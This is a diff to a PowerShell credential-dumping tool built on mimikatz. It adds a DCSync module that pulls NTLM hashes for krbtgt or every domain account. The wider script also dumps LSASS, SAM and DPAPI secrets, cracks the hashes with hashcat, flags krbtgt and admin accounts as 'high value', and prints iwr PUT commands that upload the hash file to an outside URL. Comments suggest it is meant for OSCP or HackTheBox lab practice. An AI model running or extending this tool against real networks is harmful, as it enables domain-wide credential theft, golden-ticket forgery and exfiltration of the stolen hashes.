@@ -14,16 +14,21 @@
         powershell -ep bypass -f markkatz.ps1 -Auto              # non-interactive, runs everything
         powershell -ep bypass -f markkatz.ps1 -Auto -Wordlist rockyou.txt   # also auto-crack via hashcat
         powershell -ep bypass -f markkatz.ps1 -Man                         # print the manual mimikatz commands, run nothing
+        powershell -ep bypass -f markkatz.ps1 -Module dcsync -DcsyncUser krbtgt   # needs DA/replication rights, NOT local admin
 #>
 
 [CmdletBinding()]
 param(
     [string]$MimikatzPath = "",
-    [ValidateSet("lsass", "sam", "dpapi", "all")]
+    [ValidateSet("lsass", "sam", "dpapi", "all", "dcsync")]
     [string]$Module = "",
+    [string]$DcsyncUser = "",
+    [switch]$DcsyncAll,
     [switch]$Wizard,
     [switch]$Auto,
     [switch]$Man,
+    [Alias("h")]
+    [switch]$Help,
     [switch]$Exam,
     [switch]$NoColor,
     [switch]$SkipChecks,
@@ -32,6 +37,48 @@ param(
     [string]$Wordlist,
     [string]$UploadUrl
 )
+
+if ($Help) {
+    Write-Host "markkatz -- credential-dump wizard (mimikatz engine): LSASS/SAM/DPAPI + DCSync"
+    Write-Host ""
+    Write-Host "USAGE"
+    Write-Host "  powershell -ep bypass -f markkatz.ps1 -Wizard"
+    Write-Host "  powershell -ep bypass -f markkatz.ps1 -Module <lsass|sam|dpapi|all|dcsync>"
+    Write-Host "  powershell -ep bypass -f markkatz.ps1 -Auto -Wordlist rockyou.txt"
+    Write-Host "  powershell -ep bypass -f markkatz.ps1 -Module dcsync -DcsyncUser krbtgt"
+    Write-Host "  powershell -ep bypass -f markkatz.ps1 -Man"
+    Write-Host ""
+    Write-Host "MODULES"
+    Write-Host "  lsass   sekurlsa::logonpasswords   needs local admin (SeDebugPrivilege)"
+    Write-Host "  sam     lsadump::sam                needs local admin"
+    Write-Host "  dpapi   sekurlsa::dpapi              needs local admin"
+    Write-Host "  all     all three of the above       needs local admin"
+    Write-Host "  dcsync  lsadump::dcsync               needs DA/replication rights, NOT local admin"
+    Write-Host ""
+    Write-Host "OPTIONS"
+    # Unary comma (,@(...)) on each row is required -- without it PowerShell
+    # flattens the array-of-pairs into one flat list of strings when @()
+    # collects statement output, silently turning $o[0]/$o[1] into character
+    # indexing on a single string instead of the intended two-element pair.
+    $opts = @(
+        ,@("-Wizard",            "Interactive menu for module selection")
+        ,@("-Auto",              "Force non-interactive (implied when stdin isn't a terminal)")
+        ,@("-Man",                "Print the manual command sequence only; run nothing")
+        ,@("-Help, -h",           "This screen")
+        ,@("-DcsyncUser <name>",  "Account to sync (default krbtgt) when -Module dcsync")
+        ,@("-DcsyncAll",          "Sync the whole domain instead of one account (large output)")
+        ,@("-MimikatzPath <path>", "Path to mimikatz.exe (auto-discovered under C:\Tools if omitted)")
+        ,@("-Json <path>",        "Write parsed results to a JSON file")
+        ,@("-HashFile <path>",    "Where recovered NTLM hashes are written (default markkatz_hashes.txt)")
+        ,@("-Wordlist <path>",    "If hashcat is on PATH, auto-crack and show cracked passwords")
+        ,@("-UploadUrl <url>",    "Print ready-to-paste iwr -Method Put transfer commands")
+        ,@("-SkipChecks",         "Skip the LSA Protection / Credential Guard / WDigest pre-checks")
+        ,@("-Exam",                "Trim low-signal output (hides SHA1 lines)")
+        ,@("-NoColor",             "Disable ANSI colour")
+    )
+    foreach ($o in $opts) { Write-Host ("  {0,-22}{1}" -f $o[0], $o[1]) }
+    exit 0
+}
 
 $ErrorActionPreference = "SilentlyContinue"
 $ProgressPreference    = "SilentlyContinue"
@@ -58,10 +105,10 @@ Write-Host (MAG "  ==== markkatz :: credential-dump wizard (mimikatz engine) ===
 $isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).`
     IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
 Write-Host "  user: $env:USERDOMAIN\$env:USERNAME   elevated: $isAdmin"
-if (-not $isAdmin) {
-    Write-Host (YEL "  [!] Not running elevated -- sekurlsa/lsadump need SeDebugPrivilege as local admin.")
-    Write-Host (DIM "      Re-launch from an elevated prompt: Start-Process powershell -Verb runAs")
-}
+# Elevation warning is module-aware and printed after -Module is resolved
+# (below) -- DCSync needs no local admin at all, just AD replication rights
+# for your current domain identity plus network reach to a DC, so warning
+# about SeDebugPrivilege here would be actively misleading for that module.
 
 # Locate mimikatz.exe: explicit path -> same dir as this script -> PATH ->
 # common OSCP/HTB Academy tool-drop locations (x64 preferred over Win32, since
@@ -120,6 +167,10 @@ if ($Man) {
     Write-Host "  $MimikatzPath `"privilege::debug`" `"sekurlsa::logonpasswords`" `"lsadump::sam`" `"sekurlsa::dpapi`" `"exit`""
     Write-Host (DIM "  'Access is denied' / RtlAdjustPrivilege errors mean you are not local admin yet.")
     Write-Host ""
+    Write-Host (CYN "-- DCSync -- needs DA/replication rights on YOUR domain identity, NOT local admin --")
+    Write-Host "  $MimikatzPath `"lsadump::dcsync /user:krbtgt`" `"exit`""
+    Write-Host (DIM "  Swap /user:krbtgt for any account, or /all /csv for the whole domain (large output).")
+    Write-Host ""
     Write-Host (CYN "-- Transfer any NTLM hashes off-target, hashcat is almost never on a Windows box --")
     if ($UploadUrl) {
         Write-Host "  iwr -Method Put -InFile $hashBase -Uri $UploadUrl/$hashBase"
@@ -134,11 +185,65 @@ if ($Man) {
     exit 0
 }
 
+# =================================================================== WIZARD ====
+if ($Wizard -or (-not $Module -and $Interactive)) {
+    Write-Host ""
+    Write-Host "  What do you want to pull?"
+    Write-Host "    [1] LSASS logon creds  (sekurlsa::logonpasswords -- live sessions, cleartext if WDigest/SSP cached)"
+    Write-Host "    [2] Local SAM hashes    (lsadump::sam -- needs local admin token)"
+    Write-Host "    [3] DPAPI master keys   (sekurlsa::dpapi -- unlocks saved browser/wifi/RDP creds)"
+    Write-Host "    [4] All of the above"
+    Write-Host "    [5] DCSync             (lsadump::dcsync -- needs DA/replication rights, NOT local admin)"
+    $choice = Read-Host "  Choice [4]"
+    $Module = switch ($choice) {
+        "1" { "lsass" }; "2" { "sam" }; "3" { "dpapi" }; "5" { "dcsync" }; default { "all" }
+    }
+    if ($Module -eq "dcsync" -and -not $DcsyncUser -and -not $DcsyncAll) {
+        $du = Read-Host "  Username to sync (Enter for krbtgt, or type 'all' for the whole domain)"
+        if ($du -match '^(?i)all$') { $DcsyncAll = $true } elseif ($du) { $DcsyncUser = $du } else { $DcsyncUser = "krbtgt" }
+    }
+} elseif (-not $Module) {
+    $Module = "all"
+}
+if ($Module -eq "dcsync" -and -not $DcsyncAll -and -not $DcsyncUser) { $DcsyncUser = "krbtgt" }
+
+$needsLocalAdmin = $Module -in @("lsass", "sam", "dpapi", "all")
+
+if ($needsLocalAdmin -and -not $isAdmin) {
+    Write-Host (YEL "  [!] Not running elevated -- sekurlsa/lsadump need SeDebugPrivilege as local admin.")
+    Write-Host (DIM "      Re-launch from an elevated prompt: Start-Process powershell -Verb runAs")
+}
+if ($Module -eq "dcsync") {
+    Write-Host (DIM "  DCSync needs no local admin -- it's a network call (MS-DRSR) authenticated as your")
+    Write-Host (DIM "  current domain identity. It works only if that identity has replication rights")
+    Write-Host (DIM "  (Domain Admins, or delegated Get-Changes/Get-Changes-All) and can reach a DC.")
+
+    # Cheap pre-check: are we actually in a group that typically grants
+    # replication rights? Only catches group membership, NOT rights delegated
+    # directly via ACL on the domain object (Get-Changes/Get-Changes-All
+    # granted to a specific user/group without Domain Admins membership) --
+    # that needs an ACL query against the domain root, which this doesn't do.
+    # Still runs the attempt either way; this is advance warning, not a gate.
+    try {
+        $currentId = [Security.Principal.WindowsIdentity]::GetCurrent()
+        $privGroupSids = $currentId.Groups | Where-Object { $_.Value -match '-(512|519)$' }
+        if ($privGroupSids) {
+            Write-Host (GRN "  [ok] Current token includes a Domain/Enterprise Admins SID -- DCSync is likely to work.")
+        } else {
+            Write-Host (YEL "  [i] Current token has no Domain/Enterprise Admins SID -- DCSync will likely fail,")
+            Write-Host (YEL "      UNLESS this account was separately delegated Get-Changes/Get-Changes-All rights")
+            Write-Host (YEL "      (that's ACL-based, not group membership, and isn't checked here). Trying anyway.")
+        }
+    } catch {
+        Write-Host (DIM "  [i] Couldn't check group membership -- trying DCSync anyway.")
+    }
+}
+
 # ============================================================== ENV CHECKS ====
-# These three catch the failure modes that otherwise look identical to "no
-# creds cached" -- worth a look before spending a run on a host that can't
-# give sekurlsa anything back.
-if (-not $SkipChecks) {
+# These three catch failure modes that otherwise look identical to "no creds
+# cached" for the LSASS-memory modules -- irrelevant to DCSync, which never
+# touches local LSASS, so skipped entirely for that module.
+if (-not $SkipChecks -and $needsLocalAdmin) {
     Section "Environment Checks"
 
     $lsaPPL = (Get-ItemProperty "HKLM:\SYSTEM\CurrentControlSet\Control\Lsa" -Name RunAsPPL -ErrorAction SilentlyContinue).RunAsPPL
@@ -175,28 +280,20 @@ if (-not $SkipChecks) {
     }
 }
 
-# =================================================================== WIZARD ====
-if ($Wizard -or (-not $Module -and $Interactive)) {
-    Write-Host ""
-    Write-Host "  What do you want to pull?"
-    Write-Host "    [1] LSASS logon creds  (sekurlsa::logonpasswords -- live sessions, cleartext if WDigest/SSP cached)"
-    Write-Host "    [2] Local SAM hashes    (lsadump::sam -- needs local admin token)"
-    Write-Host "    [3] DPAPI master keys   (sekurlsa::dpapi -- unlocks saved browser/wifi/RDP creds)"
-    Write-Host "    [4] All of the above"
-    $choice = Read-Host "  Choice [4]"
-    $Module = switch ($choice) {
-        "1" { "lsass" }; "2" { "sam" }; "3" { "dpapi" }; default { "all" }
-    }
-} elseif (-not $Module) {
-    $Module = "all"
-}
-
 # ============================================================= RUN MIMIKATZ ====
 $cmds = New-Object System.Collections.Generic.List[string]
-$cmds.Add("privilege::debug")
-if ($Module -in @("lsass", "all")) { $cmds.Add("sekurlsa::logonpasswords") }
-if ($Module -in @("sam", "all"))   { $cmds.Add("lsadump::sam") }
-if ($Module -in @("dpapi", "all")) { $cmds.Add("sekurlsa::dpapi") }
+if ($Module -eq "dcsync") {
+    if ($DcsyncAll) {
+        $cmds.Add("lsadump::dcsync /all /csv")
+    } else {
+        $cmds.Add("lsadump::dcsync /user:$DcsyncUser")
+    }
+} else {
+    $cmds.Add("privilege::debug")
+    if ($Module -in @("lsass", "all")) { $cmds.Add("sekurlsa::logonpasswords") }
+    if ($Module -in @("sam", "all"))   { $cmds.Add("lsadump::sam") }
+    if ($Module -in @("dpapi", "all")) { $cmds.Add("sekurlsa::dpapi") }
+}
 $cmds.Add("exit")
 
 Section "Running mimikatz ($Module)"
@@ -225,7 +322,7 @@ function Get-Section($raw, $cmd) {
     return $raw   # fallback: unrecognised banner format, parse everything
 }
 
-$results = [ordered]@{ lsass = @(); sam = @(); dpapi = @() }
+$results = [ordered]@{ lsass = @(); sam = @(); dpapi = @(); dcsync = @() }
 
 # --- sekurlsa::logonpasswords: split on each "Authentication Id :" block ------
 if ($Module -in @("lsass", "all")) {
@@ -276,8 +373,28 @@ if ($Module -in @("dpapi", "all")) {
     $results.dpapi = $results.dpapi | Sort-Object GUID, Sha1Key -Unique
 }
 
+# --- lsadump::dcsync: per-account "SAM Username" + "Hash NTLM" ----------------
+# Same field labels mimikatz uses for lsadump::sam, since both share the same
+# internal account-display routine -- reusing that regex shape, not guessing
+# a new one. Handles both a single /user: account and the repeating blocks
+# from /all uniformly via a global match.
+if ($Module -eq "dcsync") {
+    $dcDomain = $null
+    $domainMatch = [regex]::Match($raw, "\[DC\]\s*'([^']+)'\s*will be the domain")
+    if ($domainMatch.Success) { $dcDomain = $domainMatch.Groups[1].Value }
+    if (-not $dcDomain) { $dcDomain = $env:USERDNSDOMAIN }
+
+    $dcMatches = [regex]::Matches($raw, "SAM Username\s*:\s*(\S+)[\s\S]*?Hash NTLM\s*:\s*([0-9a-fA-F]{32})")
+    foreach ($m in $dcMatches) {
+        $results.dcsync += [pscustomobject]@{
+            User = $m.Groups[1].Value; Domain = $dcDomain; NTLM = $m.Groups[2].Value
+        }
+    }
+    $results.dcsync = $results.dcsync | Sort-Object User, NTLM -Unique
+}
+
 # ================================================================== OUTPUT =====
-$totalHits = $results.lsass.Count + $results.sam.Count + $results.dpapi.Count
+$totalHits = $results.lsass.Count + $results.sam.Count + $results.dpapi.Count + $results.dcsync.Count
 
 if ($results.lsass.Count -gt 0) {
     Section "LSASS Logon Credentials"
@@ -315,8 +432,29 @@ if ($results.dpapi.Count -gt 0) {
     Write-Host (DIM "  No DPAPI master keys recovered from memory.")
 }
 
+if ($results.dcsync.Count -gt 0) {
+    Section "DCSync Results"
+    # krbtgt = golden ticket material; *Admin* accounts are usually Domain
+    # Admins or equivalent -- both are worth calling out above the rest.
+    $highValue = @("krbtgt")
+    foreach ($r in $results.dcsync) {
+        $isHighValue = ($r.User -in $highValue) -or ($r.User -match "(?i)admin")
+        $label = if ($isHighValue) { RED "HIGH VALUE" } else { "" }
+        Write-Host "  $(GRN "$($r.Domain)\$($r.User)")  $label"
+        Write-Host "    ntlm      : $($r.NTLM)"
+    }
+    if ($results.dcsync | Where-Object User -eq "krbtgt") {
+        Write-Host ""
+        Write-Host (RED "  [!] krbtgt hash recovered -- this is golden-ticket material. Handle/report with care.")
+    }
+} elseif ($Module -eq "dcsync") {
+    Write-Host (DIM "  No DCSync results -- your domain identity likely lacks replication rights, or the DC is unreachable.")
+}
+
 $clear = $results.lsass | Where-Object Cleartext
-$ntlmCreds = @($results.lsass | Where-Object NTLM) + @($results.sam | ForEach-Object { [pscustomobject]@{ User=$_.User; Domain=$env:COMPUTERNAME; NTLM=$_.NTLM } })
+$ntlmCreds = @($results.lsass | Where-Object NTLM) +
+             @($results.sam | ForEach-Object { [pscustomobject]@{ User=$_.User; Domain=$env:COMPUTERNAME; NTLM=$_.NTLM } }) +
+             @($results.dcsync | ForEach-Object { [pscustomobject]@{ User=$_.User; Domain=$_.Domain; NTLM=$_.NTLM } })
 $ntlmCreds = $ntlmCreds | Sort-Object User, Domain, NTLM -Unique
 
 # --------------------------------------------------------- hash file export ---
